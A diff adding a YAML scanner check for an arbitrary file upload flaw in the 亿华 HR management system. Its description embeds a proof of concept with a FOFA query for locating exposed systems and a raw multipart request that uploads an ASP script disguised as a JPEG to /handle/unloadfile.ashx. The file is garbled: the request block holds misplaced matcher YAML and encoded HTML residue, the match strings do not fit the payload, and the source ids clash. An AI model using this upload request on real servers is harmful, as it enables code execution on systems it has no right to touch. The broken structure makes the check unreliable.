@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-5001'
+Name: '亿华人力资源管理系统-unloadfile-任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/handle/{{aspfilenammme}}'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      extractors: 
+    PostData: |-
+      - type: regex
+      part: body_1
+      name: aspfilenammme
+      group: 1
+      internal: true
+      regex:
+      - '"filename"\s*:\s*"([^"]+)"'
+      matchers:
+      - type: dsl
+      dsl:
+      - 'status_code==200 && contains(body_2,"12321")'
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】亿华人力资源管理系统-unloadfile-任意文件上传
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: yihua-unloadfile-fileupload
+  info:
+   name: 亿华人力资源管理系统-unloadfile-任意文件上传
+   author: rain
+   severity: critical
+   metadata:
+   fofa-query: body="亿华人力资源管理系统"
+  # variables:
+  # aspfilenammme: "2024012917022055_.asp"
+  http:
+   - raw:
+   - |
+   POST /handle/unloadfile.ashx HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+   Accept: application/json, text/javascript, */*; q=0.01
+   Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+   Content-Type: multipart/form-data; boundary=---------------------------21909179191068471382830692394
+   Content-Length: 456
+   ---------------------------21909179191068471382830692394
+   Content-Disposition: form-data; name="file"; filename="test.asp"
+   Content-Type: image/jpeg
+   <%Response.Write 111 * 111 %>
+   ---------------------------21909179191068471382830692394
+   Content-Disposition: form-data; name="action"
+   unloadfile
+   ---------------------
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6495）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106495
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿华人力资源管理系统-unloadfile-任意文件上传
+    Description: |
+      【语料描述】亿华人力资源管理系统-unloadfile-任意文件上传
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: yihua-unloadfile-fileupload
+      info:
+       name: 亿华人力资源管理系统-unloadfile-任意文件上传
+       author: rain
+       severity: critical
+       metadata:
+       fofa-query: body="亿华人力资源管理系统"
+      # variables:
+      # aspfilenammme: "2024012917022055_.asp"
+      http:
+       - raw:
+       - |
+       POST /handle/unloadfile.ashx HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+       Accept: application/json, text/javascript, */*; q=0.01
+       Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+       Content-Type: multipart/form-data; boundary=---------------------------21909179191068471382830692394
+       Content-Length: 456
+       ---------------------------21909179191068471382830692394
+       Content-Disposition: form-data; name="file"; filename="test.asp"
+       Content-Type: image/jpeg
+       <%Response.Write 111 * 111 %>
+       ---------------------------21909179191068471382830692394
+       Content-Disposition: form-data; name="action"
+       unloadfile
+       ---------------------
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6495）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6495)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6495). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
